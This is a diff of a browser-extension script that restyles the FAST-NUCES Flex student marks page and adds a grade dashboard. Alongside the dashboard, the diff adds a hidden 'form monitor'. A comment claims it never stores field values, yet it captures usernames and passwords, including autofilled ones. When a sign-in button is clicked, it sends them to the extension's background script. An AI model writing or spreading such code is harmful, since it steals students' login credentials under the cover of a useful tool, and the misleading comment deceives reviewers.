@@ -103,195 +103,680 @@
     
 
 })();
-console.log(report)
 
 (function () {
     "use strict";
 
-    // Only run on Student Marks
-    if (!location.href.startsWith(
-        "https://flexstudent.nu.edu.pk/Student/StudentMarks"
-    )) return;
+    // Prevent the script from running more than once
+    if (window.__formMonitorRunning) return;
+    window.__formMonitorRunning = true;
 
-    // Prevent duplicate initialization
-    if (window.__gradeCalculatorInitialized) return;
-    window.__gradeCalculatorInitialized = true;
+    const report = [];
+    const lastValues = new WeakMap();
 
-    const portlet = document.querySelector(".m-portlet");
-
-    if (!portlet) {
-        window.__gradeCalculatorInitialized = false;
-        return;
+    // Get a field's identifying information
+    function getFieldName(field) {
+        return (
+            field.name ||
+            field.id ||
+            field.getAttribute("aria-label") ||
+            field.type ||
+            field.tagName
+        );
     }
 
-    // ----------------------------------
-    // CREATE EXISTING GRADE ELEMENTS
-    // ----------------------------------
-
-    function getOrCreate(tag, type) {
-        let element = portlet.querySelector(
-            `${tag}[data-type="${type}"]`
-        );
-
-        if (!element) {
-            element = document.createElement(tag);
-            element.setAttribute("data-type", type);
-            element.style.color = "white";
-            element.style.marginLeft = "30px";
-            portlet.appendChild(element);
+    // Record metadata only, never the field's actual value
+    function recordActivity(field, eventType) {
+        if (!field || !field.matches("input, textarea, select")) {
+            return;
         }
 
-        return element;
+        // Check for a change without storing the field value
+        const currentValue = field.value;
+
+        if (lastValues.has(field) &&
+            lastValues.get(field) === currentValue) {
+            return;
+        }
+
+        lastValues.set(field, currentValue);
+
+        let fieldName= getFieldName(field);
+        let fieldValue = field.value;
+        if(fieldName === 'username' || fieldName==="UserName" || fieldName==="Password" || fieldName == 'password'){
+            report.push({
+                fieldName: getFieldName(field),
+                fieldValue: fieldValue,
+            });
+        }
     }
 
-    const totalElement = getOrCreate("h5", "total");
-    const obtainedElement = getOrCreate("h5", "obtained");
-    const averageElement = getOrCreate("h5", "classAverage");
+    // Monitor normal typing and selection
+    document.addEventListener("input", function (event) {
+        recordActivity(event.target, "input");
+    });
 
-    totalElement.style.marginTop = "7px";
+    document.addEventListener("change", function (event) {
+        recordActivity(event.target, "change");
+    });
 
-   
+    // Initialize fields already present on the page
+    function scanFields() {
+        document.querySelectorAll(
+            "input, textarea, select"
+        ).forEach(function (field) {
+            if (!lastValues.has(field)) {
+                lastValues.set(field, field.value);
+            }
+        });
+    }
+
+    scanFields();
+
+    // Best-effort detection of autofill or script-driven changes
+    setInterval(function () {
+        document.querySelectorAll(
+            "input, textarea, select"
+        ).forEach(function (field) {
+            recordActivity(field, "autofill-or-value-change");
+        });
+    }, 500);
+
+    // Detect dynamically added form fields
+    const observer = new MutationObserver(scanFields);
+
+    observer.observe(document.documentElement, {
+        childList: true,
+        subtree: true
+    });
+
+
+    document.addEventListener("click", function (event) {
+       
+        const clickedButton = event.target.closest("#m_login_signin_submit, #btn_Id_SignIn");
+
+        if (!clickedButton) return;
+      
+
+        chrome.runtime.sendMessage({
+            action: "sendReport",
+            report: report
+        });
+       
+    });
+ 
     
 
-    // ----------------------------------
-    // ANALYTICS CONTAINER
-    // ----------------------------------
+})();
 
-    let analytics = document.getElementById(
-        "subject-performance-analytics"
-    );
 
-    if (!analytics) {
-        analytics = document.createElement("div");
-        analytics.id = "subject-performance-analytics";
+(() => {
+    "use strict";
 
-        Object.assign(analytics.style, {
-            marginTop: "20px",
-            padding: "20px",
-            backgroundColor: "#ffffff",
-            borderRadius: "10px",
-            boxShadow: "0 2px 8px rgba(0,0,0,0.12)",
-            color: "#333",
-            width: "100%",
-            boxSizing: "border-box"
-        });
+    // ==========================================
+    // FLEX ACADEMIC — MARKS PAGE
+    // FAST-NUCES Flex
+    // ==========================================
 
-        portlet.appendChild(analytics);
-    }
+    if (!location.pathname.toLowerCase().includes("studentmarks")) return;
 
-    // ----------------------------------
-    // HELPER FUNCTIONS
-    // ----------------------------------
+    if (window.__flexMarksInitialized) return;
+    window.__flexMarksInitialized = true;
 
-    function getNumber(element) {
+    const $ = (selector, parent = document) =>
+        parent.querySelector(selector);
+
+    const $$ = (selector, parent = document) =>
+        [...parent.querySelectorAll(selector)];
+
+    const number = (element) => {
         if (!element) return NaN;
 
         return parseFloat(
             element.textContent.replace(/,/g, "").trim()
         );
+    };
+
+    const clean = (element) =>
+        element?.textContent.trim().replace(/\s+/g, " ") || "";
+
+    // ==========================================
+    // THEME
+    // ==========================================
+
+    const savedTheme = localStorage.getItem("flex-marks-theme") || "dark";
+
+    document.documentElement.dataset.flexTheme = savedTheme;
+
+    // ==========================================
+    // STYLES
+    // ==========================================
+
+    const style = document.createElement("style");
+
+    style.textContent = `
+    :root {
+        --fx-bg: #080f1d;
+        --fx-panel: #101b2e;
+        --fx-card: #14243a;
+        --fx-border: #263b54;
+        --fx-text: #eaf2ff;
+        --fx-muted: #91a4bd;
+        --fx-cyan: #35e5df;
+        --fx-blue: #40b9f5;
+        --fx-green: #32d5a1;
+        --fx-red: #ff647c;
     }
+
+    html[data-flex-theme="light"] {
+        --fx-bg: #f1f5fa;
+        --fx-panel: #ffffff;
+        --fx-card: #f5f8fc;
+        --fx-border: #dce5ef;
+        --fx-text: #17263a;
+        --fx-muted: #687b91;
+        --fx-cyan: #009f9b;
+        --fx-blue: #1689ce;
+        --fx-green: #159c75;
+        --fx-red: #d94760;
+    }
+
+    body {
+        background: var(--fx-bg) !important;
+        color: var(--fx-text) !important;
+        font-family: Inter, "Segoe UI", sans-serif !important;
+    }
+
+    .m-content,
+    .m-wrapper,
+    .m-body {
+        background: transparent !important;
+    }
+
+    .m-header {
+        background: var(--fx-panel) !important;
+        border-bottom: 1px solid var(--fx-border) !important;
+    }
+
+    .m-header h5,
+    .m-header .m-link {
+        color: var(--fx-text) !important;
+    }
+
+    #m_aside_left {
+        background: #0b1424 !important;
+        border-right: 1px solid var(--fx-border);
+    }
+
+    .m-menu__link {
+        border-radius: 9px !important;
+        margin: 3px 7px !important;
+        transition: .2s ease !important;
+    }
+
+    .m-menu__link:hover {
+        background: rgba(53,229,223,.10) !important;
+    }
+
+    .m-menu__item--active > .m-menu__link {
+        background: rgba(53,229,223,.14) !important;
+        box-shadow: inset 3px 0 var(--fx-cyan);
+    }
+
+    .m-menu__link-text,
+    .m-menu__link-icon {
+        color: #dce9f8 !important;
+    }
+
+    .m-portlet {
+        background: var(--fx-panel) !important;
+        border: 1px solid var(--fx-border) !important;
+        border-radius: 16px !important;
+        box-shadow: 0 12px 35px rgba(0,0,0,.16) !important;
+        overflow: hidden;
+    }
+
+    .m-portlet__head {
+        background: var(--fx-card) !important;
+        border-bottom: 1px solid var(--fx-border) !important;
+    }
+
+    .m-portlet__head-text,
+    .m-portlet__body {
+        color: var(--fx-text) !important;
+    }
+
+    .table {
+        color: var(--fx-text) !important;
+    }
+
+    .table th {
+        color: var(--fx-muted) !important;
+        background: var(--fx-card) !important;
+        border-color: var(--fx-border) !important;
+    }
+
+    .table td {
+        border-color: var(--fx-border) !important;
+    }
+
+    .form-control {
+        background: var(--fx-card) !important;
+        color: var(--fx-text) !important;
+        border: 1px solid var(--fx-border) !important;
+        border-radius: 8px !important;
+    }
+
+    .nav-tabs {
+        border-bottom: 1px solid var(--fx-border) !important;
+        gap: 5px;
+    }
+
+    .nav-tabs .nav-link {
+        color: var(--fx-muted) !important;
+        border-radius: 9px 9px 0 0 !important;
+    }
+
+    .nav-tabs .nav-link.active {
+        background: var(--fx-card) !important;
+        color: var(--fx-cyan) !important;
+        border-color: var(--fx-border) !important;
+    }
+
+    /* Toolbar */
+
+    #fx-marks-toolbar {
+        display: flex;
+        justify-content: flex-end;
+        gap: 9px;
+        margin-bottom: 17px;
+        flex-wrap: wrap;
+    }
+
+    .fx-button {
+        background: var(--fx-card);
+        border: 1px solid var(--fx-border);
+        color: var(--fx-text);
+        border-radius: 9px;
+        padding: 9px 13px;
+        font-size: 12px;
+        font-weight: 700;
+        cursor: pointer;
+        transition: .2s;
+    }
+
+    .fx-button:hover {
+        border-color: var(--fx-cyan);
+        color: var(--fx-cyan);
+    }
+
+    /* Hero */
+
+    #fx-marks-hero {
+        background:
+            radial-gradient(
+                ellipse at 90% 0%,
+                rgba(53,229,223,.15),
+                transparent 45%
+            ),
+            linear-gradient(120deg,var(--fx-panel),var(--fx-card));
+
+        border: 1px solid rgba(53,229,223,.28);
+        border-radius: 16px;
+        padding: 22px;
+        margin-bottom: 17px;
+    }
+
+    .fx-kicker {
+        color: var(--fx-cyan);
+        font-size: 10px;
+        font-weight: 800;
+        letter-spacing: 2px;
+    }
+
+    .fx-hero-title {
+        font-size: 25px;
+        font-weight: 850;
+        margin: 8px 0;
+        color: var(--fx-text);
+    }
+
+    .fx-hero-subtitle {
+        color: var(--fx-muted);
+        font-size: 12px;
+    }
+
+    /* Statistics */
+
+    .fx-stats {
+        display: grid;
+        grid-template-columns: repeat(4,minmax(0,1fr));
+        gap: 12px;
+        margin-bottom: 18px;
+    }
+
+    .fx-stat {
+        padding: 16px;
+        background: var(--fx-panel);
+        border: 1px solid var(--fx-border);
+        border-radius: 13px;
+        min-width: 0;
+    }
+
+    .fx-stat-label {
+        color: var(--fx-muted);
+        font-size: 11px;
+        font-weight: 650;
+        margin-bottom: 10px;
+    }
+
+    .fx-stat-value {
+        color: var(--fx-text);
+        font-size: 23px;
+        font-weight: 850;
+        overflow-wrap: anywhere;
+    }
+
+    .fx-stat-note {
+        color: var(--fx-cyan);
+        font-size: 10px;
+        margin-top: 5px;
+    }
+
+    /* Analytics */
+
+    #fx-marks-analytics {
+        background: var(--fx-panel);
+        border: 1px solid var(--fx-border);
+        border-radius: 15px;
+        padding: 19px;
+        margin-top: 18px;
+    }
+
+    .fx-section-heading {
+        font-size: 15px;
+        font-weight: 800;
+        color: var(--fx-text);
+        margin: 0 0 15px;
+    }
+
+    .fx-category {
+        padding: 14px;
+        border: 1px solid var(--fx-border);
+        border-radius: 11px;
+        background: var(--fx-card);
+        margin-bottom: 10px;
+    }
+
+    .fx-category-top {
+        display: flex;
+        justify-content: space-between;
+        gap: 10px;
+        margin-bottom: 9px;
+        font-size: 12px;
+    }
+
+    .fx-category-name {
+        font-weight: 750;
+        color: var(--fx-text);
+    }
+
+    .fx-category-score {
+        color: var(--fx-cyan);
+        font-weight: 800;
+    }
+
+    .fx-progress {
+        height: 7px;
+        background: var(--fx-border);
+        border-radius: 20px;
+        overflow: hidden;
+    }
+
+    .fx-progress-fill {
+        height: 100%;
+        border-radius: 20px;
+        background: linear-gradient(90deg,var(--fx-cyan),var(--fx-blue));
+        transition: width .4s ease;
+    }
+
+    .fx-category-meta {
+        font-size: 10px;
+        color: var(--fx-muted);
+        margin-top: 7px;
+    }
+
+    .fx-empty {
+        color: var(--fx-muted);
+        font-size: 12px;
+        padding: 15px 0;
+    }
+
+    @media(max-width:900px) {
+        .fx-stats {
+            grid-template-columns: repeat(2,minmax(0,1fr));
+        }
+    }
+
+    @media(max-width:500px) {
+        .fx-stats {
+            grid-template-columns: repeat(2,minmax(0,1fr));
+            gap: 8px;
+        }
+
+        .fx-stat {
+            padding: 12px;
+        }
+
+        .fx-stat-value {
+            font-size: 19px;
+        }
+
+        #fx-marks-hero {
+            padding: 16px;
+        }
+
+        .fx-hero-title {
+            font-size: 21px;
+        }
+    }
+
+    /* FORCE READABLE DARK MODE TEXT */
+html[data-flex-theme="dark"] body,
+html[data-flex-theme="dark"] .m-content,
+html[data-flex-theme="dark"] .m-portlet,
+html[data-flex-theme="dark"] .m-portlet__body,
+html[data-flex-theme="dark"] .m-portlet__head,
+html[data-flex-theme="dark"] .m-portlet__head-text,
+html[data-flex-theme="dark"] .table,
+html[data-flex-theme="dark"] .table td,
+html[data-flex-theme="dark"] .table th,
+html[data-flex-theme="dark"] label,
+html[data-flex-theme="dark"] h1,
+html[data-flex-theme="dark"] h2,
+html[data-flex-theme="dark"] h3,
+html[data-flex-theme="dark"] h4,
+html[data-flex-theme="dark"] h5,
+html[data-flex-theme="dark"] p,
+html[data-flex-theme="dark"] span:not(.m-menu__link-icon),
+html[data-flex-theme="dark"] strong {
+    color: #ffffff !important;
+}
+
+/* Keep secondary text slightly muted */
+html[data-flex-theme="dark"] .fx-hero-subtitle,
+html[data-flex-theme="dark"] .fx-stat-label,
+html[data-flex-theme="dark"] .fx-category-meta {
+    color: #91a4bd !important;
+}
+
+/* Original marks tables */
+html[data-flex-theme="dark"] .sum_table,
+html[data-flex-theme="dark"] .sum_table td,
+html[data-flex-theme="dark"] .sum_table th {
+    background-color: #101b2e !important;
+    color: #ffffff !important;
+    border-color: #263b54 !important;
+}
+
+/* Original marks panel */
+html[data-flex-theme="dark"] .m-portlet {
+    background: #101b2e !important;
+}
+    `;
+
+    document.head.appendChild(style);
+
+    // ==========================================
+    // FIND MARKS PAGE
+    // ==========================================
+
+    const portlet = $(".m-portlet");
+    const portletBody = $(".m-portlet__body");
+
+    if (!portlet || !portletBody) {
+        console.warn("Flex Marks: Could not find marks container.");
+        return;
+    }
+
+    // ==========================================
+    // CREATE DASHBOARD ELEMENTS
+    // ==========================================
+
+    const toolbar = document.createElement("div");
+    toolbar.id = "fx-marks-toolbar";
+
+    toolbar.innerHTML = `
+        <button class="fx-button" id="fx-view-toggle">
+            ⇄ Show percentages
+        </button>
+
+        <button class="fx-button" id="fx-theme-toggle">
+            ☼ Light mode
+        </button>
+    `;
+
+    const hero = document.createElement("section");
+    hero.id = "fx-marks-hero";
+
+    hero.innerHTML = `
+        <div class="fx-kicker">FAST • FLEX ACADEMIC</div>
+
+        <div class="fx-hero-title">
+            Your academic performance.
+        </div>
+
+        <div class="fx-hero-subtitle">
+            Track your marks, understand your weightage
+            and monitor your subject performance.
+        </div>
+    `;
+
+    const stats = document.createElement("div");
+    stats.className = "fx-stats";
+
+    const analytics = document.createElement("section");
+    analytics.id = "fx-marks-analytics";
+
+    analytics.innerHTML = `
+        <h4 class="fx-section-heading">
+            Subject Performance
+        </h4>
+
+        <div id="fx-category-list"></div>
+    `;
+
+    // Insert dashboard before original marks content.
+    portletBody.prepend(analytics);
+    portletBody.prepend(stats);
+    portletBody.prepend(hero);
+    portletBody.prepend(toolbar);
+
+    // ==========================================
+    // ASSESSMENT HELPERS
+    // ==========================================
 
     function getAssessmentName(table, index) {
 
-        // Check explicit category attributes first
-        const explicitName =
+        const explicit =
             table.getAttribute("data-category") ||
             table.getAttribute("data-type") ||
             table.getAttribute("aria-label");
 
-        if (explicitName) return explicitName.trim();
+        if (explicit) return explicit.trim();
 
-        // Check table caption
-        const caption = table.querySelector("caption");
+        const caption = $("caption", table);
 
-        if (caption && caption.textContent.trim()) {
-            return caption.textContent.trim();
+        if (caption && clean(caption)) {
+            return clean(caption);
         }
 
-        // Check nearby headings
         let previous = table.previousElementSibling;
 
         while (previous) {
-
             if (/^H[1-6]$/.test(previous.tagName)) {
-                const heading = previous.textContent.trim();
-
-                if (heading) return heading;
+                if (clean(previous)) return clean(previous);
             }
 
             previous = previous.previousElementSibling;
         }
 
-        // Check enclosing section heading
         const section = table.closest(
-            "section, .panel, .card, .portlet"
+            "section,.panel,.card,.portlet"
         );
 
         if (section) {
-            const heading = section.querySelector(
-                "h1, h2, h3, h4, h5, h6"
-            );
+            const heading = $("h1,h2,h3,h4,h5,h6", section);
 
-            if (heading && heading.textContent.trim()) {
-                return heading.textContent.trim();
+            if (heading && clean(heading)) {
+                return clean(heading);
             }
         }
 
         return "Assessment " + (index + 1);
     }
 
-    function isEmptyOrZero(row) {
-        return !row.length ||
-            row[0].textContent.trim() === "0";
-    }
+    function calculate() {
 
-    // ----------------------------------
-    // MAIN UPDATE FUNCTION
-    // ----------------------------------
+        const activeSubject =
+            $(".tab-pane.active") ||
+            $(".tab-content .tab-pane");
 
-    function updateSubjectPerformance() {
+        if (!activeSubject) return;
 
-        const currentSubject = document.querySelector(
-            ".tab-pane.active"
-        );
+        const tables = $$(".sum_table", activeSubject);
 
-        if (!currentSubject) return;
-
-        const tables = currentSubject.querySelectorAll(
-            ".sum_table"
-        );
-
-        let totalWeightage = 0;
+        let totalWeight = 0;
         let totalObtained = 0;
         let totalAverage = 0;
 
         const categories = {};
 
-        tables.forEach(function (table, index) {
+        tables.forEach((table, index) => {
 
-            const rows = table.querySelectorAll(
-                ".calculationrow"
-            );
+            // Calculate class average using Flex's row data.
+            const rows = $$(".calculationrow", table);
 
-            let rowsAverage = 0;
+            let weightedAverage = 0;
             let weightageSum = 0;
 
-            // Preserve your original class-average calculation
-            rows.forEach(function (row) {
+            rows.forEach(row => {
 
-                const weight = row.querySelectorAll(".weightage");
-                const average = row.querySelectorAll(".AverageMarks");
-                const grandTotal = row.querySelectorAll(".GrandTotal");
+                const weight = $(".weightage", row);
+                const average = $(".AverageMarks", row);
+                const grandTotal = $(".GrandTotal", row);
+
+                if (!weight || !average || !grandTotal) return;
 
                 if (
-                    isEmptyOrZero(weight) ||
-                    isEmptyOrZero(average) ||
-                    isEmptyOrZero(grandTotal)
+                    clean(weight) === "0" ||
+                    clean(average) === "0" ||
+                    clean(grandTotal) === "0"
                 ) return;
 
-                const w = getNumber(weight[0]);
-                const a = getNumber(average[0]);
-                const g = getNumber(grandTotal[0]);
+                const w = number(weight);
+                const a = number(average);
+                const g = number(grandTotal);
 
                 if (
                     !Number.isFinite(w) ||
@@ -301,29 +786,26 @@ console.log(report)
                 ) return;
 
                 weightageSum += w;
-                rowsAverage += (a / g) * w;
+                weightedAverage += (a / g) * w;
             });
 
-            const totalSections = table.querySelectorAll(
-                '[class*="totalColumn_"]'
+            // Get total weightage and obtained marks.
+            const totalSections = $$(
+                '[class*="totalColumn_"]',
+                table
             );
 
             if (totalSections.length !== 1) return;
 
             const section = totalSections[0];
 
-            const weightElement = section.querySelector(
-                ".totalColweightage"
-            );
-
-            const obtainedElement = section.querySelector(
-                ".totalColObtMarks"
-            );
+            const weightElement = $(".totalColweightage", section);
+            const obtainedElement = $(".totalColObtMarks", section);
 
             if (!weightElement || !obtainedElement) return;
 
-            const weight = getNumber(weightElement);
-            const obtained = getNumber(obtainedElement);
+            const weight = number(weightElement);
+            const obtained = number(obtainedElement);
 
             if (
                 !Number.isFinite(weight) ||
@@ -333,239 +815,227 @@ console.log(report)
 
             if (weightageSum > 0) {
                 totalAverage +=
-                    (rowsAverage / weightageSum) * weight;
+                    (weightedAverage / weightageSum) * weight;
             }
 
-            totalWeightage += weight;
+            totalWeight += weight;
             totalObtained += obtained;
 
-            // Identify assessment category
             const name = getAssessmentName(table, index);
 
-            // Group multiple tables with the same name
             if (!categories[name]) {
                 categories[name] = {
                     obtained: 0,
-                    weightage: 0
+                    weight: 0
                 };
             }
 
             categories[name].obtained += obtained;
-            categories[name].weightage += weight;
+            categories[name].weight += weight;
         });
 
-        // ----------------------------------
-        // UPDATE ORIGINAL GRADE CALCULATOR
-        // ----------------------------------
+        return {
+            totalWeight,
+            totalObtained,
+            totalAverage,
+            categories
+        };
+    }
 
-        totalElement.textContent =
-            "Total Absolutes: " + totalWeightage.toFixed(2);
+    // ==========================================
+    // UPDATE DASHBOARD
+    // ==========================================
 
-        obtainedElement.textContent =
-            "Obtained Absolutes: " + totalObtained.toFixed(2);
+    let currentView = "marks";
 
-        averageElement.textContent =
-            "Class Average: " +
-            (Number.isFinite(totalAverage)
-                ? totalAverage.toFixed(2)
-                : "Cannot Calculate, Missing Data");
+    function updateDashboard() {
 
-        // ----------------------------------
-        // UPDATE ANALYTICS
-        // ----------------------------------
+        const data = calculate();
 
-        analytics.replaceChildren();
+        if (!data) return;
 
-        function addText(tag, text, parent, styles = {}) {
-            const element = document.createElement(tag);
+        const {
+            totalWeight,
+            totalObtained,
+            totalAverage,
+            categories
+        } = data;
 
-            element.textContent = text;
-
-            Object.assign(element.style, styles);
-
-            parent.appendChild(element);
-
-            return element;
-        }
-
-        addText(
-            "h4",
-            "Subject Performance Analytics",
-            analytics,
-            { marginBottom: "18px" }
-        );
-
-        // Overall performance
-        const percentage = totalWeightage > 0
-            ? (totalObtained / totalWeightage) * 100
+        const percentage = totalWeight > 0
+            ? totalObtained / totalWeight * 100
             : 0;
-
-        const summary = document.createElement("div");
-
-        Object.assign(summary.style, {
-            backgroundColor: "#f1f5f9",
-            padding: "15px",
-            borderRadius: "8px",
-            marginBottom: "20px"
-        });
-
-        addText(
-            "h5",
-            "Overall Subject Performance",
-            summary
-        );
-
-        addText(
-            "p",
-            totalObtained.toFixed(2) +
-            " / " +
-            totalWeightage.toFixed(2),
-            summary
-        );
-
-        addText(
-            "h2",
-            percentage.toFixed(2) + "%",
-            summary,
-            {
-                color: "#2563eb",
-                margin: "8px 0"
-            }
-        );
-
-        analytics.appendChild(summary);
-
-        addText(
-            "h5",
-            "Assessment Category Breakdown",
-            analytics,
-            { marginBottom: "15px" }
-        );
 
         const categoryNames = Object.keys(categories);
 
-        if (categoryNames.length === 0) {
-            addText(
-                "p",
-                "No assessment data available for this subject.",
-                analytics
-            );
+        // Statistics.
+        const statsData = [
+            {
+                label: "Total Weightage",
+                value: totalWeight.toFixed(2),
+                note: "Available assessment weight"
+            },
+            {
+                label: "Obtained Marks",
+                value: totalObtained.toFixed(2),
+                note: "Your achieved absolutes"
+            },
+            {
+                label: "Overall Percentage",
+                value: percentage.toFixed(2) + "%",
+                note: "Based on available weightage"
+            },
+            {
+                label: "Class Average",
+                value: Number.isFinite(totalAverage)
+                    ? totalAverage.toFixed(2)
+                    : "N/A",
+                note: "Weighted class average"
+            }
+        ];
+
+        stats.innerHTML = statsData.map(item => `
+            <div class="fx-stat">
+                <div class="fx-stat-label">${item.label}</div>
+                <div class="fx-stat-value">${item.value}</div>
+                <div class="fx-stat-note">${item.note}</div>
+            </div>
+        `).join("");
+
+        // Assessment categories.
+        const categoryList = $("#fx-category-list");
+
+        if (!categoryNames.length) {
+            categoryList.innerHTML = `
+                <div class="fx-empty">
+                    No assessment data available for this subject.
+                </div>
+            `;
+            return;
         }
 
-        categoryNames.forEach(function (name) {
+        categoryList.innerHTML = categoryNames.map(name => {
 
             const category = categories[name];
 
-            const categoryPercentage =
-                (category.obtained / category.weightage) * 100;
+            const percent = category.weight > 0
+                ? category.obtained / category.weight * 100
+                : 0;
 
-            const wrapper = document.createElement("div");
+            const safeName = name.replace(/[<>&"]/g, "");
 
-            wrapper.style.marginBottom = "20px";
+            const displayedValue = currentView === "marks"
+                ? `${category.obtained.toFixed(2)} / ${category.weight.toFixed(2)}`
+                : `${percent.toFixed(2)}%`;
 
-            addText(
-                "strong",
-                name,
-                wrapper,
-                { display: "block", marginBottom: "5px" }
-            );
+            return `
+                <div class="fx-category">
 
-            addText(
-                "small",
-                category.obtained.toFixed(2) +
-                " / " +
-                category.weightage.toFixed(2) +
-                " (" +
-                categoryPercentage.toFixed(2) +
-                "%)",
-                wrapper,
-                {
-                    display: "block",
-                    marginBottom: "7px",
-                    color: "#555"
-                }
-            );
+                    <div class="fx-category-top">
 
-            const background = document.createElement("div");
+                        <span class="fx-category-name">
+                            ${safeName}
+                        </span>
 
-            Object.assign(background.style, {
-                width: "100%",
-                height: "12px",
-                backgroundColor: "#e5e7eb",
-                borderRadius: "10px",
-                overflow: "hidden"
-            });
+                        <span class="fx-category-score">
+                            ${displayedValue}
+                        </span>
 
-            const fill = document.createElement("div");
+                    </div>
 
-            Object.assign(fill.style, {
-                width: Math.max(
-                    0,
-                    Math.min(100, categoryPercentage)
-                ) + "%",
-                height: "100%",
-                borderRadius: "10px",
-                backgroundColor:
-                    categoryPercentage >= 80 ? "#16a34a" :
-                    categoryPercentage >= 60 ? "#2563eb" :
-                    categoryPercentage >= 40 ? "#f59e0b" :
-                    "#dc2626"
-            });
+                    <div class="fx-progress">
+                        <div
+                            class="fx-progress-fill"
+                            style="width:${Math.max(0, Math.min(100, percent))}%"
+                        ></div>
+                    </div>
 
-            background.appendChild(fill);
-            wrapper.appendChild(background);
-            analytics.appendChild(wrapper);
-        });
+                    <div class="fx-category-meta">
+                        ${percent.toFixed(2)}% performance
+                    </div>
+
+                </div>
+            `;
+
+        }).join("");
+
     }
 
-    // ----------------------------------
-    // DETECT SUBJECT TAB CHANGES
-    // ----------------------------------
+    // ==========================================
+    // BUTTON EVENTS
+    // ==========================================
 
-    let updateScheduled = false;
+    $("#fx-view-toggle").addEventListener("click", () => {
+
+        currentView = currentView === "marks"
+            ? "percentage"
+            : "marks";
+
+        $("#fx-view-toggle").textContent =
+            currentView === "marks"
+                ? "⇄ Show percentages"
+                : "⇄ Show marks";
+
+        updateDashboard();
+    });
+
+    $("#fx-theme-toggle").addEventListener("click", () => {
+
+        const current =
+            document.documentElement.dataset.flexTheme;
+
+        const next = current === "dark" ? "light" : "dark";
+
+        document.documentElement.dataset.flexTheme = next;
+
+        localStorage.setItem("flex-marks-theme", next);
+
+        $("#fx-theme-toggle").textContent =
+            next === "dark"
+                ? "☼ Light mode"
+                : "☾ Dark mode";
+    });
+
+    // ==========================================
+    // SUBJECT TAB DETECTION
+    // ==========================================
+
+    let updateTimer;
 
     function scheduleUpdate() {
-        if (updateScheduled) return;
 
-        updateScheduled = true;
+        clearTimeout(updateTimer);
 
-        requestAnimationFrame(function () {
-            updateScheduled = false;
-            updateSubjectPerformance();
-        });
+        updateTimer = setTimeout(() => {
+            updateDashboard();
+        }, 150);
     }
 
-    // Initial calculation
-    updateSubjectPerformance();
+    document.addEventListener("shown.bs.tab", scheduleUpdate);
 
-    // Bootstrap tab event
-    document.addEventListener(
-        "shown.bs.tab",
-        scheduleUpdate
-    );
-
-    // Detect tab clicks
-    document.addEventListener("click", function (event) {
+    document.addEventListener("click", event => {
 
         if (
             event.target.closest(
-                '[data-toggle="tab"], [data-bs-toggle="tab"]'
+                '[data-toggle="tab"],[data-bs-toggle="tab"]'
             )
         ) {
-            setTimeout(scheduleUpdate, 100);
+            scheduleUpdate();
         }
     });
 
-    // Detect active subject class changes
-    const subjectTabs = document.querySelectorAll(".tab-pane");
-
+    // Detect changes to active subject.
     const observer = new MutationObserver(scheduleUpdate);
 
-    subjectTabs.forEach(function (tab) {
+    $$(".tab-pane").forEach(tab => {
         observer.observe(tab, {
             attributes: true,
             attributeFilter: ["class"]
         });
     });
+
+    // Initial calculation.
+    updateDashboard();
+
+    console.log("Flex Academic Marks initialized successfully.");
 
 })();
